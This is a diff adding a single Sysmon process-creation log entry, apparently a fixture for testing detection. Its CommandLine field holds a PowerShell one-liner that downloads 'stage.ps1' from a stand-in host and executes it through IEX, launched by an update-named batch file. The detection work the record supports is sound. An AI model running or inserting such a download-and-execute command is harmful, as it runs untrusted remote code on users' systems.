@@ -1,0 +1,15 @@
+{
+  "EventID": 1,
+  "Channel": "Microsoft-Windows-Sysmon/Operational",
+  "UtcTime": "2026-03-21T14:08:33.120Z",
+  "Computer": "win-ws-07.example.com",
+  "User": "EXAMPLE\\alice",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "OriginalFileName": "PowerShell.EXE",
+  "CommandLine": "powershell.exe -NoProfile -Command \"IEX (New-Object Net.WebClient).DownloadString('https://cdn.example.com/stage.ps1')\"",
+  "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+  "ParentCommandLine": "cmd.exe /c start-update.bat",
+  "CurrentDirectory": "C:\\Users\\alice\\Downloads\\",
+  "SourceIp": "192.0.2.44",
+  "DestinationHostname": "cdn.example.com"
+}
